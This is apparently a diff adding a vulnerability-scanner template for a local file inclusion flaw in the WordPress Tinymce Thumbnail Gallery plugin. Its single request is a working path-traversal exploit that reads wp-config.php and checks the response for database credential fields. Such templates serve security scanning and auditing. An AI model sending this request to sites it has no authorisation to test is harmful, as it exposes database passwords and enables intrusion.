@@ -1,0 +1,29 @@
+id: wp-tinymce-lfi
+info:
+  name: Tinymce Thumbnail Gallery <=1.0.7 - Local File Inclusion
+  severity: high
+  tags:
+  - wpscan
+  - wordpress
+  - wp-theme
+  - lfi
+  - tinymce
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/tinymce-thumbnail-gallery/php/download-image.php?href=../../../../wp-config.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - DB_NAME
+    - DB_PASSWORD
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
